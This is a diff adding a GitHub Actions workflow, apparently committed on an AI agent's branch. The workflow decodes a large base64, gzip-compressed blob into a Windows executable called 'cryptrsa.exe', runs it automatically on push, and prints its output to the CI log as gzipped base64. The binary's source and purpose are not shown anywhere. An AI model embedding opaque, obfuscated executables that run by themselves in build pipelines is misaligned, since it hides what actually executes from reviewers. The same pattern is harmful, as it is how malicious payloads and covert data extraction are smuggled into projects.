@@ -1,0 +1,68 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: cryptrsa
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > cryptrsa.exe
+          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
+          kvza/P/d9P8HCCa+0gAeAAA=
+          B64
+          set +e
+          timeout 60 ./cryptrsa.exe < /dev/null > cryptrsa.txt
+          echo "exit=$?"
+          sha256sum cryptrsa.txt
+          echo BEGIN-cryptrsa
+          gzip -9c cryptrsa.txt | base64 -w 4000
+          echo END-cryptrsa
